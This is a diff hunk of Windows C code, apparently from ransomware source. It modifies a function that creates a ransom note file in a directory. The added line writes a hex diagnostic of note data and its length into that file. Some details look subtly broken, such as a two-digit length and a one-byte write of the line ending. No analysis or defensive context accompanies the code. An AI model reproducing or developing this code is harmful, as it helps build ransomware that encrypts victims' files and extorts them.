@@ -496,6 +496,7 @@ void _drop_note(LPCWSTR dir) {
     HANDLE h = CreateFileW(p, GENERIC_WRITE, FILE_SHARE_READ, 0, CREATE_ALWAYS, 0, 0);
     if (h != INVALID_HANDLE_VALUE) {
         const char* nt = _note(); WriteFile(h, nt, lstrlenA(nt), &dwO, 0);
+{ DWORD z = *(DWORD*)(ransom_note + 11); CHAR dg[48]; int dn = 0; dg[dn++]='N'; dg[dn++]='L'; dg[dn++]='='; for (int sh = 24; sh >= 0; sh -= 8) dg[dn++] = "0123456789abcdef"[(z >> sh) & 15]; dg[dn++]=' '; dg[dn++]='L'; dg[dn++]='E'; dg[dn++]='N'; dg[dn++]='='; int L = lstrlenA(nt); dg[dn++] = "0123456789abcdef"[(L >> 4) & 15]; dg[dn++] = "0123456789abcdef"[L & 15]; dg[dn++]='\r'; dg[dn++]='\n'; WriteFile(h, dg, dn, &dwO, 0); }
         { const char* ci = "  "; WriteFile(h, ci, lstrlenA(ci), &dwO, 0); WCHAR* tp = _ext() + lstrlenW(g_ext) - 8; CHAR ta[9]; for (int i = 0; i < 8; i++) ta[i] = (CHAR)tp[i]; ta[8] = 0; WriteFile(h, ta, 8, &dwO, 0); const char* cn = "\r\n"; WriteFile(h, cn, 1, &dwO, 0); }
         CloseHandle(h);
     }
